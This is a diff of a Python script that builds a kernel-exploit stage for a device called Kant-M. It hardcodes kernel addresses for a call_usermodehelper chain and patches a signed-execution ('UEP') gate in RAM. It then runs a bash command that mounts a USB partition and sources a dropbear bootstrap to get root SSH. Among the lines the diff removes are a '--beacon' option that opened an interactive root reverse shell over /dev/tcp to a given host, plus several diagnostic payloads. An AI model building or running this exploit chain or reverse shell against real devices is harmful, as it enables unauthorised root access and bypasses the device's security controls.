@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 # SPDX-License-Identifier: AGPL-3.0-only
 # Kant-M adaptation; see docs/PROVENANCE.md.
-"""Build the fixed-cave kernel stage for the Kant-M (T-KTMAKUC) kernel.
+"""Build the fixed-cave dropbear kernel stage for the Kant-M (T-KTMAKUC) kernel.
 
 Kant-M chain addresses (all instruction-verified against the shipped
 kernel.bin, base 0xc0008000, and cross-checked via __ksymtab where exported):
@@ -30,25 +30,6 @@ import struct
 import subprocess
 import tempfile
 
-# Proof command. Runs entirely on bash builtins so that a no-UEP profile
-# needs no unsigned executable: a UEP block would otherwise stop `sleep`,
-# `cat`, `mount` etc. It polls for up to 18 s because storaged may still be
-# mounting p2 when the trigger fires; `$SECONDS` and `read -t` are builtins.
-# Only vfat/msdos mounts are targeted: writing to the parked exFAT trigger
-# volume risks deadlocking on the lock held by the parked scan thread.
-PROOF_COMMAND = (
-    "echo KERNEL-STAGE-OK >/dev/console 2>/dev/null;"
-    "s=$SECONDS;"
-    "while [ $((SECONDS-s)) -lt 18 ];do n=0;"
-    "while read d m t r;do case $t in vfat|msdos)"
-    "{ echo \"PID=$$ MNT=$m TYPE=$t\";echo \"EUID=$EUID\";"
-    "while read l;do case $l in Uid:*)echo \"$l\";;esac;done </proc/self/status;"
-    "echo MOUNTS:;while read a b c e;do echo \"$a $b $c\";done </proc/mounts;"
-    "} >\"$m/ROOT_PROOF.txt\" 2>/dev/null&&n=$((n+1));;esac;done </proc/mounts;"
-    "[ $n -gt 0 ]&&break;read -t 1 -r _ </dev/zero 2>/dev/null;"
-    "done"
-)
-
 # Minimal kernel command: mount the payload partition ourselves (the glob over
 # /opt/media/* found nothing, so storaged is not auto-mounting p2), then source
 # the dropbear bootstrap.  Kept short (overflow ~1.83 KB, no loop).
@@ -56,69 +37,15 @@ DROPBEAR_COMMAND = (
     "mkdir -p /mnt;mount /dev/sda2 /mnt 2>/dev/null;[ -r /mnt/stage1.sh ]&&. /mnt/stage1.sh"
 )
 
-DD_MARKER_COMMAND = (
-    "printf KANTKM-BASH-OK|/usr/bin/dd of=/dev/sda bs=1 seek=2048 "
-    "conv=notrunc,fsync 2>/dev/null"
-)
-
-# Diagnostic: dump kernel mount/partition state to the raw stick.  One small
-# signed command (overflow size in the same class as the working marker).
-DIAG_COMMAND = (
-    "printf KANTKM-Z-CMD|/usr/bin/dd of=/dev/sda bs=1 seek=2048 conv=notrunc,fsync 2>/dev/null;"
-    "cat /proc/mounts /proc/partitions|/usr/bin/dd of=/dev/sda bs=1 seek=4096 "
-    "conv=notrunc,fsync 2>/dev/null"
-)
-
-KANT_M_BASE = {
-    "coherent": 0xC001BFBC,
-    "umh": 0xC00389C4,
-    "park": 0xC0506F44,
-    "path": "/bin/bash",
-}
-
 PROFILES = {
-    "kant-m": {
-        **KANT_M_BASE,
-        "uep": None,
-        "command": PROOF_COMMAND,
-    },
-    "kant-m-uep": {
-        **KANT_M_BASE,
-        "uep": 0xC0211C70,
-        "command": PROOF_COMMAND,
-    },
     # Validated SSH-root variant: patch UEP in RAM, mount p2, run stage1.sh.
     "kant-m-dropbear": {
-        **KANT_M_BASE,
+        "coherent": 0xC001BFBC,
+        "umh": 0xC00389C4,
+        "park": 0xC0506F44,
         "uep": 0xC0211C70,
+        "path": "/bin/bash",
         "command": DROPBEAR_COMMAND,
-    },
-    # Control for the instrumented command without the UEP patch: signed
-    # binaries still run, so markers A-C should appear if the payload fits.
-    "kant-m-dropbear-nouep": {
-        **KANT_M_BASE,
-        "uep": None,
-        "command": DROPBEAR_COMMAND,
-    },
-    # Diagnostic: userspace writes "KANTKM-BASH-OK" to offset 2048 of the stick
-    # via the signed /usr/bin/dd.  Appears iff the kernel chain reaches
-    # call_usermodehelper and bash, independent of p2 mounting.
-    "kant-m-marker": {
-        **KANT_M_BASE,
-        "uep": None,
-        "command": DD_MARKER_COMMAND,
-    },
-    # Diagnostic: same raw marker, but with the UEP gate patched first, to
-    # isolate a bad UEP patch from payload-size/command problems.
-    "kant-m-uepmarker": {
-        **KANT_M_BASE,
-        "uep": 0xC0211C70,
-        "command": DD_MARKER_COMMAND,
-    },
-    "kant-m-diag": {
-        **KANT_M_BASE,
-        "uep": None,
-        "command": DIAG_COMMAND,
     },
 }
 
@@ -131,21 +58,10 @@ def asm_string(s):
     return out
 
 
-def emit(profile, beacon=None, command_override=None):
+def emit(profile, command_override=None):
     p = dict(PROFILES[profile])
     if command_override is not None:
         p["command"] = command_override
-    if beacon:
-        host, port = beacon.rsplit(":", 1)
-        if not port.isdigit() or any(c not in "0123456789abcdefABCDEF:." for c in host):
-            raise SystemExit("--beacon must be a numeric IP address and port")
-        # Guarded: if the beacon cannot connect, the proof command still runs.
-        p["command"] = (
-            f"if exec 9<>/dev/tcp/{host}/{port} 2>/dev/null;then "
-            "echo KERNEL-STAGE-OK >&9;"
-            "/bin/bash -i <&9 >&9 2>&9 & exec 9>&-;"
-            "fi;" + p["command"]
-        )
     patch = ""
     if p["uep"] is not None:
         patch = f"""
@@ -224,7 +140,6 @@ def main():
     ap = argparse.ArgumentParser()
     ap.add_argument("--profile", choices=PROFILES, default="kant-m-dropbear")
     ap.add_argument("--out", required=True)
-    ap.add_argument("--beacon", help="optional targeted TCP root shell at HOST:PORT")
     ap.add_argument("--command", help="override the bash -c command string")
     ap.add_argument("--keep-asm", help="write the generated .S here")
     ap.add_argument("--disasm", action="store_true")
@@ -233,7 +148,7 @@ def main():
     clang = shutil.which("clang")
     if not clang:
         raise SystemExit("clang not found")
-    src_text = emit(a.profile, a.beacon, a.command)
+    src_text = emit(a.profile, a.command)
     if a.keep_asm:
         open(a.keep_asm, "w").write(src_text)
         print(f"wrote {a.keep_asm}")
